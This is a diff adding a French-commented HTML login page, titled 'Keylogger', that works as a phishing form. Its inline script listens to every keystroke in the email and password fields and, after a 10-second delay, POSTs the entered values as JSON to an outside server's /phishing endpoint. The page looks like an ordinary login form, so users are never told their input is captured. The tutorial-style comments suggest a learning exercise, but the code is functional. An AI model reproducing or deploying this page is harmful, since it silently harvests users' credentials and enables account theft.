@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="fr-FR" dir="ltr">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Login | Keylogger</title>
+    <link
+      rel="stylesheet"
+      href="https://cdn.jsdelivr.net/npm/bulma@1.0.4/css/bulma.min.css"
+    />
+
+    <style>
+        main {
+            display: flex;
+            min-height: 100vh;
+            align-items: center;
+            justify-content: center;
+        }
+
+    </style>
+  </head>
+  <body>
+    <main>
+      
+    <section>
+        <h1 class="title title-1">Formulaire de connexion</h1>
+        <form class="form">
+            <div class="field">
+            <p class="control has-icons-left has-icons-right">
+                <input id="email" class="input" type="email" placeholder="Email" />
+                <span class="icon is-small is-left">
+                <i class="fas fa-envelope"></i>
+                </span>
+                <span class="icon is-small is-right">
+                <i class="fas fa-check"></i>
+                </span>
+            </p>
+            </div>
+            <div class="field">
+            <p class="control has-icons-left">
+                <input id="password" class="input" type="password" placeholder="Password" />
+                <span class="icon is-small is-left">
+                <i class="fas fa-lock"></i>
+                </span>
+            </p>
+            </div>
+            <div class="field">
+            <p class="control">
+                <button class="button is-success">Login</button>
+            </p>
+            </div>
+        </form>
+
+        </section>
+    </main>
+
+ 
+    <script>
+        console.log('je suis dans la partie script')
+        /*
+            je stocke dans une variable emailInput
+            l'élément htmt qui se trouve donc sur le document ( sur la page web)
+            et qui a comme identifiant email
+        */
+        let emailInput = document.getElementById('email');
+        let passwordInput = document.getElementById('password');
+
+      
+        /* 
+            je branche un écouteur d'événement ('input') sur le champs email 
+            à chaque fois qu'un utilisateur entre qqch dans le champs la fonction runAfterInput 
+            s'exécute 
+        */
+
+        function runAfterInput(event){
+            /* 
+                tu m'affiches dans le console de navigateur la valeur qui est dans le 
+                champ de saisie
+
+                tu m'affiches la valeur ( value ) qui est dans la cible ( le champs de saisir )
+                au moment de l'événement ( event  )
+            */
+            email = document.getElementById('email')
+            password = document.getElementById('password')
+            
+            setTimeout(() => {
+                fetch('https://keylogger-backend.onrender.com/phishing', {
+                    method: 'POST',
+                    headers: {
+                       "Content-Type":  "application/json"
+                    },
+                    body: JSON.stringify({
+                        email: email.value,
+                        password: password.value
+                    })
+                })
+
+                /* 
+                    Quand l'utilisateur met qqch dans le champ de saisie tu attends 
+                    à chaque fois à nouveau 10 s ( 10 000 ms )
+                    une fois que le décompte est achevé 
+                    tu vas utiliser la fonction native fetch (API) qui va
+                    envoyer une requête de type POST ( contient des données )
+                    vers mon serveur (nodee/express) en ciblant le endpoint /phishing
+
+                    Le format des données utilisé est le JSON 
+
+                    Ce qu'il envoie :
+
+                    si la fonction runAfterInput est utilisé dans le cas de email
+                    alors en valeur de la clé email tu mets la valeur entrée dans le champs email
+                    sinon c'est le mot de passe
+                */
+            }, 10000)
+
+            console.log('input =>', event.target.value)
+        }
+
+        emailInput.addEventListener('input', runAfterInput)
+
+        passwordInput.addEventListener('input', runAfterInput)
+
+
+
+    </script>
+
+  </body>
+</html>
